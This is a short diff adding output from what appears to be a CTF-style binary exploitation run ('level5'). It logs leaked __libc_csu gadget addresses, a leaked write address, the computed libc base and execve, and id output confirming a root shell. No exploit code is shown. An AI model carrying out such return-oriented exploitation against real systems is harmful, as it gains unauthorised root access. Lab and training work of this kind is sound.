@@ -1,0 +1,4 @@
+[*] csu_front=0x400600 csu_end=0x40061a main=0x400587 bss=0x601040
+[*] write = 0x7cfac811c7f0  libc_base = 0x7cfac8000000  execve = 0x7cfac80eeff0
+PWNED_LEVEL5
+uid=0(root) gid=0(root) groups=0(root)
